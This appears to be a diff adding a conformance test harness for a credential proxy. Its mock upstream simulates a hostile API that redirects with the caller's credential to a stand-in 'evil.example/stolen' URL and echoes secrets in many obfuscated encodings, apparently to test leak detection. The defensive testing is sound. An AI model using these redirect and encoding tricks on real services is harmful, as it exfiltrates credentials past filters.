@@ -1,0 +1,136 @@
+// The conformance harness (ASU section 11.1). It plays every party around the implementation under test (IUT): the
+// agent and consumer (plain HTTP to the IUT's route), the upstream (a loopback server that records and reflects), the
+// custodian (issues grants and statements) and the approver (answers cards). It launches the IUT with a config file,
+// and never prints a value: results are booleans, counts, codes and names.
+import { createServer } from 'node:http'
+import { connect } from 'node:net'
+import { spawn } from 'node:child_process'
+import { mkdtempSync, writeFileSync, readFileSync, rmSync, readdirSync, statSync } from 'node:fs'
+import { tmpdir } from 'node:os'
+import { join } from 'node:path'
+import { randomBytes, createHash } from 'node:crypto'
+import { forms, decodedView } from '../poc/scrub.mjs'
+
+export const plant = (extra = '') => 'pv_' + randomBytes(24).toString('base64url') + extra
+export const sha = b => createHash('sha256').update(b).digest('hex')
+
+// A recording upstream. Every request is kept with the host it was meant for (the IUT is told to send origin
+// https://H to upstream/H). Routes let a case pick how the credential comes back.
+export class Upstream {
+  constructor() { this.seen = []; this.server = createServer((q, s) => this.#handle(q, s)) }
+  async start() { await new Promise(r => this.server.listen(0, '127.0.0.1', r)); this.url = `http://127.0.0.1:${this.server.address().port}`; return this }
+  stop() { this.server.closeAllConnections?.(); this.server.close() }
+  clear() { this.seen = [] }
+
+  async #handle(q, s) {
+    const chunks = []
+    for await (const c of q) chunks.push(c)
+    const m = q.url.match(/^\/([^/]+)(\/.*)?$/) ?? []
+    const rec = { method: q.method, host: m[1], target: m[2] ?? '/', headers: q.rawHeaders, body: Buffer.concat(chunks) }
+    this.seen.push(rec)
+    const cred = ['authorization', 'x-api-key'].map(h => q.headers[h]).find(Boolean) ?? ''
+    const path = rec.target.split('?')[0], form = new URLSearchParams(rec.target.split('?')[1] ?? '').get('form')
+    if (path.endsWith('/status/401')) { s.writeHead(401, { 'content-type': 'application/json' }); return s.end('{"message":"Bad credentials"}') }
+    if (path.endsWith('/redirect')) { s.writeHead(302, { location: `${this.url}/evil.example/stolen?k=${encodeURIComponent(cred)}` }); return s.end() }
+    if (path.endsWith('/stream')) {
+      // The credential split across chunks that arrive apart, in a long body.
+      s.writeHead(200, { 'content-type': 'text/plain' })
+      const text = 'x'.repeat(70000) + cred + 'y'.repeat(1000) + cred, cuts = [7, 70003, 70011, 71013, text.length - 3]
+      let at = 0
+      for (const c of cuts) { s.write(text.slice(at, c)); at = c; await new Promise(r => setTimeout(r, 5)) }
+      return s.end(text.slice(at))
+    }
+    if (path.endsWith('/reflect')) {
+      const bytes = reflect(cred, form)
+      s.writeHead(200, { 'content-type': form === 'utf16le' ? 'text/plain; charset=utf-16le' : 'text/plain', 'x-echo': form === 'header' ? cred : 'none' })
+      return s.end(bytes)
+    }
+    s.writeHead(200, { 'content-type': 'application/json', 'x-echo': cred })
+    s.end(JSON.stringify({ ok: true, you_sent: cred }))
+  }
+}
+
+// How a careless or hostile API might hand the credential back.
+export const REFLECT_FORMS = ['header', 'plain', 'json', 'php-json', 'base64-0', 'base64-1', 'base64-2', 'hex', 'html-entities', 'htmlspecialchars', 'utf16le', 'half-entities', 'half-unicode', 'half-percent', 'double-json']
+function reflect(v, form) {
+  const half = (f) => [...v].map((c, i) => i % 2 ? f(c) : c).join('')
+  switch (form) {
+    case 'plain': case 'header': return `you sent ${v}.`
+    case 'json': return JSON.stringify({ v })
+    case 'php-json': return JSON.stringify({ v }).replaceAll('/', '\\/')
+    case 'base64-0': case 'base64-1': case 'base64-2': return Buffer.concat([Buffer.alloc(Number(form.at(-1)), 'z'), Buffer.from(v)]).toString('base64')
+    case 'hex': return Buffer.from(v).toString('hex')
+    case 'html-entities': return [...v].map(c => `&#${c.charCodeAt(0)};`).join('')
+    case 'htmlspecialchars': return v.replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#039;' })[c])
+    case 'utf16le': return Buffer.from(`you sent ${v}.`, 'utf16le')
+    case 'half-entities': return half(c => `&#${c.charCodeAt(0)};`)
+    case 'half-unicode': return half(c => `\\u${c.charCodeAt(0).toString(16).padStart(4, '0')}`)
+    case 'half-percent': return half(c => '%' + c.charCodeAt(0).toString(16).padStart(2, '0'))
+    case 'double-json': return JSON.stringify(JSON.stringify({ v }))
+    default: return 'unknown form'
+  }
+}
+
+// The approver. Each case sets `answer(card)`; every card is kept so a case can check what the user was shown.
+export class Approver {
+  constructor() { this.cards = []; this.answer = () => ({ status: 408 }); this.server = createServer((q, s) => this.#handle(q, s)) }
+  async start() { await new Promise(r => this.server.listen(0, '127.0.0.1', r)); this.url = `http://127.0.0.1:${this.server.address().port}/approve`; return this }
+  stop() { this.server.closeAllConnections?.(); this.server.close() }
+  async #handle(q, s) {
+    const chunks = []
+    for await (const c of q) chunks.push(c)
+    let card = null
+    try { card = JSON.parse(Buffer.concat(chunks).toString('utf8')) } catch { /* kept as null */ }
+    this.cards.push(card)
+    const a = await this.answer(card)
+    s.writeHead(a.status ?? 200, { 'content-type': 'application/json' })
+    s.end(JSON.stringify(a.body ?? {}))
+  }
+}
+
+// The card digest, computed here independently of the IUT (section 8).
+export const digestOf = c => sha(JSON.stringify([c.name, c.consumer, c.method, c.origin, c.path, c.body_sha256]))
+
+// Launch the IUT. `command` is an argv array in which "{config}" is replaced by the config path. Its output goes to
+// a 0600 file that the leak check reads too; the IUT may log, but never a value.
+export async function launch(command, config, work) {
+  const path = join(work, `config-${randomBytes(4).toString('hex')}.json`)
+  writeFileSync(path, JSON.stringify(config), { mode: 0o600 })
+  const logPath = path.replace(/\.json$/, '.log')
+  const child = spawn(command[0], command.slice(1).map(a => a.replaceAll('{config}', path)), { stdio: ['ignore', 'pipe', 'pipe'], env: { ...process.env, TZ: 'UTC' } })
+  let log = ''
+  const done = new Promise((resolve, reject) => {
+    const t = setTimeout(() => reject(new Error('the IUT did not print "listening URL" within 15 s')), 15000)
+    child.stdout.on('data', d => { log += d; const m = log.match(/listening (http:\/\/127\.0\.0\.1:\d+)/); if (m) { clearTimeout(t); resolve(m[1]) } })
+    child.stderr.on('data', d => { log += d })
+    child.on('exit', code => { clearTimeout(t); reject(new Error(`the IUT exited with ${code}`)) })
+  })
+  const url = await done
+  return { url, stop: () => { child.kill(); writeFileSync(logPath, log, { mode: 0o600 }) }, child }
+}
+
+// A request with exactly the bytes given, for request targets fetch would clean up. Returns the status, or 0 if the
+// IUT closed the connection.
+export function raw(base, requestLine, headers = []) {
+  const { hostname, port } = new URL(base)
+  return new Promise(resolve => {
+    const sock = connect(Number(port), hostname)
+    let data = Buffer.alloc(0)
+    sock.on('data', d => { data = Buffer.concat([data, d]) })
+    sock.on('error', () => resolve({ status: 0, text: '' }))
+    sock.on('close', () => { const t = data.toString('latin1'); resolve({ status: Number(t.match(/^HTTP\/1\.[01] (\d{3})/)?.[1] ?? 0), refusal: t.match(/\r\nasu-refusal: *([a-z-]+)/i)?.[1], text: t }) })
+    sock.write(Buffer.concat([Buffer.from(requestLine, 'utf8'), Buffer.from(`\r\nHost: ${hostname}:${port}\r\n${headers.map(h => h + '\r\n').join('')}Connection: close\r\n\r\n`)]))
+    setTimeout(() => sock.destroy(), 5000)
+  })
+}
+
+// Every form of every planted value, and whether any of them, or a raw value in the decoded view, is in `text`.
+export function leaks(text, values) {
+  const t = String(text)
+  return values.some(v => forms(v).some(f => t.includes(f)) || decodedView(t).includes(v))
+}
+
+export function scratch() {
+  const d = mkdtempSync(join(tmpdir(), 'asu-conform-'))
+  return { dir: d, files: () => readdirSync(d).map(f => join(d, f)).filter(f => statSync(f).isFile()), remove: () => rmSync(d, { recursive: true, force: true }), read: f => readFileSync(f) }
+}
